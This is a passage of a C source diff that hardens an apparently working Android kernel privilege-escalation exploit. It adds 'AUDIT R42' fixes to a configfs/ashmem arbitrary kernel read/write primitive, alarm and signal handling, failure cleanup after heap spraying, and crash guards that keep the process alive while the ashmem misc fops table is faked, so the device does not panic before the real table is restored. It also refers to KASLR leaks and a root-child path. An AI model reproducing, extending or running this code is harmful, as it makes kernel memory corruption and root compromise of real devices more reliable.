-    prepare_ctx.memfds[i] = -1;
-    kill_child(prepare_ctx.childs[i]);
+  }
+  free_ctx_storage(&prepare_ctx);
+  free_ctx_storage(&spray_ctx);
+  free_ctx_storage(&pre_ctx);
+  free_ctx_storage(&post_ctx);
+  free(skb_buf);
+  skb_buf = NULL;
+  if (ks != NULL) {
+    kernelsnitch_cleanup(ks);
+    ks = NULL;
   }
 
   return base;
+
+fail:
+  /* AUDIT R42: unified failure cleanup — no leaked pause children, memfds,
+   * sockets, skb_buf or ks; caller sees 0 and can retry/restore fops. */
+  reclaim_skb_sent_count = 0;
+  close_reclaim_sockets();
+  if (pcp_shaping_sv[0] >= 0) {
+    close(pcp_shaping_sv[0]);
+    pcp_shaping_sv[0] = -1;
+  }
+  if (pcp_shaping_sv[1] >= 0) {
+    close(pcp_shaping_sv[1]);
+    pcp_shaping_sv[1] = -1;
+  }
+  cleanup_page_prepare_state();
+  return 0;
 }
 
 uintptr_t prepare_good_kernel_page(int payload_mode) {
@@ -1279,7 +1469,14 @@ uintptr_t prepare_good_kernel_page(int payload_mode) {
 static void cfg_alarm_nop(int sig) {
   (void)sig;
 }
-static void cfg_alarm_set(struct sigaction *old) {
+/* AUDIT R42: serialize cfg_alarm_set..restore so concurrent/nested configfs
+ * ops cannot steal or clobber each other's SIGALRM handler. */
+static pthread_mutex_t g_cfg_alarm_mtx = PTHREAD_MUTEX_INITIALIZER;
+
+static unsigned int cfg_alarm_set(struct sigaction *old) {
+  /* AUDIT R42: disarm any pre-existing (watchdog/nested) alarm and remember
+   * its remaining seconds so restore can put it back. */
+  unsigned int remaining = alarm(0);
   struct sigaction sa;
   memset(&sa, 0, sizeof(sa));
   sa.sa_handler = cfg_alarm_nop;
@@ -1287,10 +1484,15 @@ static void cfg_alarm_set(struct sigaction *old) {
   sa.sa_flags = 0; /* no SA_RESTART: syscalls get EINTR */
   sigaction(SIGALRM, &sa, old);
   alarm(2);
+  return remaining;
 }
-static void cfg_alarm_restore(const struct sigaction *old) {
+static void cfg_alarm_restore(const struct sigaction *old,
+                              unsigned int remaining) {
   alarm(0);
   sigaction(SIGALRM, old, NULL);
+  if (remaining > 0) { /* AUDIT R42: restore caller/watchdog alarm */
+    alarm(remaining);
+  }
 }
 
 ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t len) {
@@ -1299,20 +1501,23 @@ ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t l
   put64(blob, CFG_BIN_BUFFER_OFF - ASHMEM_NAME_PREFIX_LEN, target);
   put32(blob, CFG_BIN_BUFFER_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, len);
   put32(blob, CFG_CB_MAX_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
+  pthread_mutex_lock(&g_cfg_alarm_mtx); /* AUDIT R42 */
   struct sigaction sa_old;
-  cfg_alarm_set(&sa_old);
+  unsigned int cfg_rem = cfg_alarm_set(&sa_old);
   errno = 0;
   int set_ret = try_set_ashmem_name_blob(fd, blob, sizeof(blob));
   int set_errno = errno;
   if (set_ret != 0) {
-    cfg_alarm_restore(&sa_old);
+    cfg_alarm_restore(&sa_old, cfg_rem);
+    pthread_mutex_unlock(&g_cfg_alarm_mtx);
     errno = set_errno;
     return -1;
   }
 
   errno = 0;
   ssize_t wr = pwrite(fd, data, len, 0);
-  cfg_alarm_restore(&sa_old);
+  cfg_alarm_restore(&sa_old, cfg_rem);
+  pthread_mutex_unlock(&g_cfg_alarm_mtx);
   return wr;
 }
 
@@ -1323,8 +1528,9 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
   uintptr_t page = target - (uintptr_t)pos;
   put64(blob, CFG_PAGE_OFF - ASHMEM_NAME_PREFIX_LEN, page);
   put32(blob, CFG_NEEDS_READ_FILL_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
+  pthread_mutex_lock(&g_cfg_alarm_mtx); /* AUDIT R42 */
   struct sigaction sa_old;
-  cfg_alarm_set(&sa_old);
+  unsigned int cfg_rem = cfg_alarm_set(&sa_old);
   errno = 0;
   int set_ret = try_set_ashmem_name_blob(fd, blob, sizeof(blob));
   int set_errno = errno;
@@ -1334,7 +1540,8 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
           (unsigned long long)pos, len);
   fsync(STDERR_FILENO);
   if (set_ret != 0) {
-    cfg_alarm_restore(&sa_old);
+    cfg_alarm_restore(&sa_old, cfg_rem);
+    pthread_mutex_unlock(&g_cfg_alarm_mtx);
     errno = set_errno;
     return -1;
   }
@@ -1342,7 +1549,8 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
   errno = 0;
   ssize_t rd = pread(fd, data, len, pos);
   pr_info("cfg rd: pread ret=%zd errno=%d\n", rd, rd < 0 ? errno : 0);
-  cfg_alarm_restore(&sa_old);
+  cfg_alarm_restore(&sa_old, cfg_rem);
+  pthread_mutex_unlock(&g_cfg_alarm_mtx);
   return rd;
 }
 
@@ -1500,15 +1708,17 @@ static volatile sig_atomic_t g_guard_armed;
 static void fatal_signal_handler(int sig) {
   g_fatal_signal = sig;
   if (!g_guard_armed) {
-    /* Kernel is still clean: behave exactly like the default disposition so
-     * `timeout 115`, Ctrl-C and the launcher's SIGTERM keep working. */
+    /* AUDIT R42: kernel clean -> default disposition via raw syscalls only
+     * (no memset, no libc raise); tgkill targets THIS thread (tgid+tid) so a
+     * process-directed or thread-directed fatal signal kills us reliably. */
     struct sigaction sa;
-    memset(&sa, 0, sizeof(sa));
+    for (size_t i = 0; i < sizeof(sa) / sizeof(unsigned long); i++) {
+      ((unsigned long *)&sa)[i] = 0;
+    }
     sa.sa_handler = SIG_DFL;
-    sigemptyset(&sa.sa_mask);
-    (void)sigaction(sig, &sa, NULL);
-    (void)raise(sig);
-    return;
+    syscall(SYS_rt_sigaction, sig, &sa, NULL, sizeof(sa.sa_mask));
+    syscall(SYS_tgkill, getpid(), syscall(SYS_gettid), sig);
+    _exit(128 + sig);
   }
   (void)!write(STDERR_FILENO, FATAL_PARK_MSG, sizeof(FATAL_PARK_MSG) - 1);
   for (;;) {
@@ -1516,48 +1726,105 @@ static void fatal_signal_handler(int sig) {
   }
 }
 
+/* AUDIT R42: static 64 KB alternate signal stack for SA_ONSTACK so stack-
+ * overflow SIGSEGV handlers still run without touching a broken stack. */
+static unsigned char g_crash_guard_altstack[64 * 1024];
+
 void install_crash_guards(void) {
   static int done;
   if (done) {
     return;
   }
   done = 1;
+  stack_t ss;
+  ss.ss_sp = g_crash_guard_altstack;
+  ss.ss_size = sizeof(g_crash_guard_altstack);
+  ss.ss_flags = 0;
+  if (sigaltstack(&ss, NULL) != 0) {
+    pr_warning("install_crash_guards: sigaltstack failed errno=%d\n", errno);
+  }
   struct sigaction sa;
   memset(&sa, 0, sizeof(sa));
   sa.sa_handler = fatal_signal_handler;
   sigemptyset(&sa.sa_mask);
-  sa.sa_flags = 0; /* deliberately no SA_RESTART: we trap and park */
+  sa.sa_flags = SA_ONSTACK; /* deliberately no SA_RESTART: we trap and park */
   /*
-   * AUDIT A-17: process-terminating signals generated by this program itself
-   * are included on purpose — they are the most likely way a C-level bug
-   * manifests, and any of them firing while *ashmem_misc.fops is fake would
-   * otherwise panic the device.
+   * AUDIT A-17 / R42: process-terminating signals generated by this program
+   * itself are included on purpose, plus SIGALRM. configfs temporarily
+   * installs cfg_alarm_nop (restoring sa_old on exit), so its own timeout
+   * SIGALRM is unaffected while stray/watchdog SIGALRM outside configfs is
+   * guarded like every other fatal signal.
    */
   const int sigs[] = {
       SIGINT,  SIGTERM, SIGHUP, SIGPIPE, SIGQUIT, /* external: operator/launcher */
       SIGSEGV, SIGBUS,  SIGABRT, SIGILL, SIGFPE,  /* internal: our own bug */
+      SIGALRM, /* AUDIT R42 */
   };
   for (size_t i = 0; i < sizeof(sigs) / sizeof(sigs[0]); i++) {
     (void)sigaction(sigs[i], &sa, NULL);
   }
 }
 
-/* Called immediately before the destructive *ashmem_misc.fops write. From
- * here until restore_real_fops_or_park() verifies the real table, the process
- * must not die. */
+/*
+ * AUDIT H-3 (round 30, 2026-12-27): the guard is no longer armed only right
+ * before the *ashmem_misc.fops store. The FIRST destructive write is the
+ * slide stage's pselect (GhostLock writeback into the boot_id render slot),
+ * so slide_leak_kernel_base() arms it right after snapshotting the true
+ * boot_id and before its first pselect write (slide.c). main.c arms it again
+ * at aso_after_kaslr for the GHOSTLOCK_FORCE path, and before the FOPS_PI_ONLY
+ * diagnostic's set_pselect_write_mode. From the first destructive write until
+ * restore_real_fops_or_park() verifies the real table — OR until an early
+ * return that never touched *misc.fops disarms it — the process must not die.
+ *
+ * Idempotent: the extra arm at aso_after_kaslr (after slide already armed it)
+ * must not repeat the warning.
+ */
 void arm_kernel_dirty_guard(void) {
+  if (g_guard_armed) {
+    return;
+  }
   g_guard_armed = 1;
   pr_warning("crash guard ARMED — fatal signals (incl. SIGSEGV/SIGBUS/SIGABRT) "
-             "now park instead of exiting until misc.fops is verified "
-             "restored\n");
+             "now park instead of exiting from the first destructive write "
+             "(slide pselect) until misc.fops is verified restored or an "
+             "early return disarms\n");
   fsync(STDERR_FILENO);
 }
 
+/*
+ * Disarm call sites (round 32, CROSS-F4 — this replaces the round-30 claim
+ * that disarm happens in "exactly two situations"):
+ *  - in run_exploit() after restore_real_fops_or_park() returned with the real
+ *    *misc.fops table verified, and on the early returns that follow a slide
+ *    run or the FOPS_PI_ONLY diagnostic but never leave *misc.fops fake
+ *    (SLIDE_ONLY, BOOT_ID_LEAK_ONLY, KASLR/page-prep misses, FOPS_DRYRUN, and
+ *    the consumer-miss / FOPS_PI_ONLY paths after their verified restore);
+ *  - in the child branch of clone_child() and clone_leak_child() (util.c) and
+ *    of prepare_pipe_buffer_page() (pipe.c): they never touch the ashmem fops
+ *    table and must die on SIGTERM instead of parking forever.
+ *
+ * NOT every forked child disarms. spawn_root_child() (root.c) and the slide
+ * attempt child (slide.c) inherit g_guard_armed=1 and keep the fatal-signal
+ * handler, so a SIGTERM/SIGSEGV there parks instead of exiting. The Swordfish
+ * watcher child (umh_root.c) inherits it too, until its execve() resets the
+ * dispositions; the magica_run()/late-load children are forked only from the
+ * already-armed root child and exec as well. This is accepted: those children
+ * do not race the parent's restore, and GHOSTLOCK_FOPS_SKIP_CFI=1 never calls
+ * the root-child path at all. A child that does touch *misc.fops must not
+ * disarm.
+ *
+ * Note: disarm never verifies the kernel state itself — callers must only
+ * call it once *misc.fops is known real or was never written.
+ */
 void disarm_kernel_dirty_guard(void) {
   g_guard_armed = 0;
 }
 
 int crash_guard_signal(void) { return (int)g_fatal_signal; }
+
+/* AUDIT R42: shared query helpers declared in common.h. */
+int crash_guard_fatal_signal(void) { return (int)g_fatal_signal != 0; }
+int crash_guard_is_armed(void) { return (int)g_guard_armed != 0; }
 
 /*
  * AUDIT H-2/H-4 (round 2, 2026-12-05): "is module X loaded?" used a single
@@ -1588,6 +1855,7 @@ int proc_modules_has(const char *name) {
   size_t carry_len = 0;
   size_t total = 0;
   int found = 0;
+  int line_discard = 0; /* AUDIT R42: drop until '\n' once line is too long */
   carry[0] = '\0';
 
   while (!found && total < kMaxTotal) {
@@ -1599,35 +1867,43 @@ int proc_modules_has(const char *name) {
       break;
     }
     total += (size_t)n;
-    buf[n] = '\0';
-    const char *p = buf;
-    while (*p && !found) {
-      const char *nl = strchr(p, '\n');
-      size_t seg_len = nl ? (size_t)(nl - p) : strlen(p);
-      if (carry_len + seg_len < sizeof(carry)) {
-        memcpy(carry + carry_len, p, seg_len);
-        carry_len += seg_len;
-        carry[carry_len] = '\0';
-      } else {
-        carry[0] = '\0';
-        carry_len = 0;
-      }
+    size_t pos = 0;
+    while (pos < (size_t)n && !found) {
+      const char *nl = memchr(buf + pos, '\n', (size_t)n - pos);
+      size_t seg_len = nl ? (size_t)(nl - (buf + pos)) : ((size_t)n - pos);
       if (nl) {
-        /* complete line in carry: match the module-name field (first token) */
-        if (carry_len >= name_len &&
-            strncmp(carry, name, name_len) == 0 &&
-            (carry[name_len] == ' ' || carry[name_len] == '\t' ||
-             carry[name_len] == '\0')) {
-          found = 1;
-        } else if (strstr(carry, name) != NULL) {
-          /* fallback: accept a substring hit anywhere on the line */
-          found = 1;
+        /* AUDIT R42: match ONLY the first token (module name) exactly; no
+         * strstr() substring fallback (avoids false positives). */
+        if (!line_discard && carry_len + seg_len < sizeof(carry)) {
+          memcpy(carry + carry_len, buf + pos, seg_len);
+          carry_len += seg_len;
+          carry[carry_len] = '\0';
+          if (carry_len >= name_len &&
+              strncmp(carry, name, name_len) == 0 &&
+              (carry[name_len] == ' ' || carry[name_len] == '\t' ||
+               carry[name_len] == '\0')) {
+            found = 1;
+          }
         }
         carry[0] = '\0';
         carry_len = 0;
-        p = nl + 1;
+        line_discard = 0;
+        pos += seg_len + 1; /* past '\n' (loop back edge preserved) */
       } else {
-        break; /* partial line: keep in carry, wait for the next chunk */
+        /* partial line at end of chunk: retain fragment for next read() */
+        if (!line_discard) {
+          if (carry_len + seg_len < sizeof(carry)) {
+            memcpy(carry + carry_len, buf + pos, seg_len);
+            carry_len += seg_len;
+            carry[carry_len] = '\0';
+          } else {
+            /* overlong line: discard it entirely up to its newline */
+            carry[0] = '\0';
+            carry_len = 0;
+            line_discard = 1;
+          }
+        }
+        pos += seg_len;
       }
     }
   }
